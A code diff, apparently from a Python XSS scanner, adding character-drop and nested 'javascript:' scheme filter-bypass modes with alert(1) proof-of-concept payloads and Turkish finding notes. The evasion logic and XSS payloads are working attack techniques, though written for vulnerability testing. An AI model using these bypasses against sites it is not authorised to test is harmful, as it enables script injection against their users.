@@ -1285,6 +1285,94 @@ def _strip_mode(send, mk, pr):
     return {"working": working, "status": last[0], "body": last[1], "gone": gone}
 
 
+DROP_CHARS = "_-.~|^!*;,:$@+\t\n\x00"
+DROP_BASES = ("<script>alert(1)</script>", "<img src=x onerror=alert(1)>",
+              "<svg onload=alert(1)>", "<details open ontoggle=alert(1)>")
+DROP_SENDS = 8
+DROP_BLOCKS = 5
+SCHEME_ATTR_RE = re.compile(
+    r"""(?:href|src|action|formaction|data|xlink:href)\s*=\s*["']?\s*javascript:alert\(1\)""",
+    re.I)
+
+
+def _dropchar_mode(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal" or not pr.get("refs"):
+        return None
+    letters = "abcdefghijklmnopqrstuvwxyz"
+    end = mk[::-1]
+    probe = "0".join(letters[i] + c + letters[i] for i, c in enumerate(DROP_CHARS))
+    r = send(mk + probe + end)
+    if r is None or _is_block(r):
+        return None
+    try:
+        body = r.text or ""
+    except Exception:
+        return None
+    a = body.find(mk)
+    b = body.find(end, a + 1) if a >= 0 else -1
+    if a < 0 or b < 0:
+        return None
+    seg = body[a + len(mk):b]
+    gone = [c for i, c in enumerate(DROP_CHARS)
+            if letters[i] * 2 in seg and letters[i] + c + letters[i] not in seg]
+    if not gone or len(gone) > len(DROP_CHARS) // 2:
+        return None
+    ctxs = pr.get("contexts") or ()
+    cm = pr.get("char_map") or {}
+    pre = ""
+    if ctxs and "html" not in ctxs:
+        pre = '">' if cm.get('"') else ("'>" if cm.get("'") else "")
+    working = []
+    sent = 0
+    blocks = 0
+    last = (r.status_code, body)
+    for base in DROP_BASES:
+        for keep_call, edge in ((True, False), (True, True), (False, True)):
+            if sent >= DROP_SENDS or blocks >= DROP_BLOCKS or len(working) >= 2:
+                break
+            v = pre + transport.drop_insert(base, gone[0], keep_call, edge)
+            sent += 1
+            pr2 = send(v)
+            if pr2 is None:
+                continue
+            if _is_block(pr2):
+                blocks += 1
+                continue
+            try:
+                txt = pr2.text or ""
+            except Exception:
+                continue
+            if _tag_landed(txt, base) and detect.payload_lands(txt, base, "html"):
+                working.append(v)
+                last = (pr2.status_code, txt)
+                break
+    if not working:
+        return None
+    return {"working": working, "status": last[0], "body": last[1], "dropchar": gone[0]}
+
+
+def _scheme_mode(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal" or "uri" not in (pr.get("contexts") or ()):
+        return None
+    once = _nest("javascript:")
+    for v in (once + "alert(1)", _nest("javascript:", once) + "alert(1)"):
+        r = send(v)
+        if r is None or _is_block(r):
+            continue
+        try:
+            txt = r.text or ""
+        except Exception:
+            continue
+        if SCHEME_ATTR_RE.search(txt):
+            return {"working": [v], "status": r.status_code, "body": txt, "ctx": "uri",
+                    "gone": ["javascript:"]}
+    return None
+
+
+def _late_modes(send, mk, pr):
+    return _scheme_mode(send, mk, pr) or _dropchar_mode(send, mk, pr)
+
+
 SANITIZER_PROBE = '<b>%s</b><a href="/%s">%s</a>'
 SANITIZER_BLOCKS = 3
 SANITIZER_SET = (
@@ -1422,6 +1510,13 @@ def _tag_finding(url, param, mk, tm, method="GET"):
         f["how"] = "strip-bypass"
         f["note"] = ("suzgec su parcalari tek geciste siliyor: %s; ic ice yazilan yuk "
                      "silindikten sonra calisir halde kaldi" % ", ".join(tm["gone"][:8]))
+    if tm.get("dropchar"):
+        f["probe"] = "dropchar"
+        f["how"] = "char-drop-bypass"
+        f["drop_char"] = tm["dropchar"]
+        f["note"] = ("suzgec denetimden SONRA %r karakterini siliyor; anahtar sozcuklerin "
+                     "icine bu karakter konunca denetim tanimiyor, silinince yuk calisir "
+                     "halde kaliyor" % tm["dropchar"])
     if tm.get("sanitizer"):
         f["probe"] = "sanitizer"
         f["note"] = ("temizleyici bazi etiketlere izin veriyor; tehlikeli oznitelik "
@@ -1537,6 +1632,12 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
         if f is None and not recall and not _spent(send):
             tm = (_tag_mode(send, mk, pr, payloads_list) or _sanitizer_mode(send, mk, pr)
                   or _repair_mode(send, mk, pr) or _strip_mode(send, mk, pr))
+            if tm is not None:
+                f = _tag_finding(url, name, mk, tm)
+                _log_param({"mode": "tag", "status": tm["status"]}, "GET", url, name,
+                           "bulgu", f, working=tm["working"])
+        if not recall and _weak(f):
+            tm = _late_modes(send, mk, pr)
             if tm is not None:
                 f = _tag_finding(url, name, mk, tm)
                 _log_param({"mode": "tag", "status": tm["status"]}, "GET", url, name,
@@ -1776,6 +1877,12 @@ def scan_form(client, action, fields, payloads_list=None, blind=None, evade=Fals
         if f is None and not recall and not _spent(send):
             tm = (_tag_mode(send, mk, pr, payloads_list) or _sanitizer_mode(send, mk, pr)
                   or _repair_mode(send, mk, pr) or _strip_mode(send, mk, pr))
+            if tm is not None:
+                f = _tag_finding(action, name, mk, tm, method)
+                _log_param({"mode": "tag", "status": tm["status"]}, method, action, name,
+                           "bulgu", f, working=tm["working"])
+        if not recall and _weak(f):
+            tm = _late_modes(send, mk, pr)
             if tm is not None:
                 f = _tag_finding(action, name, mk, tm, method)
                 _log_param({"mode": "tag", "status": tm["status"]}, method, action, name,
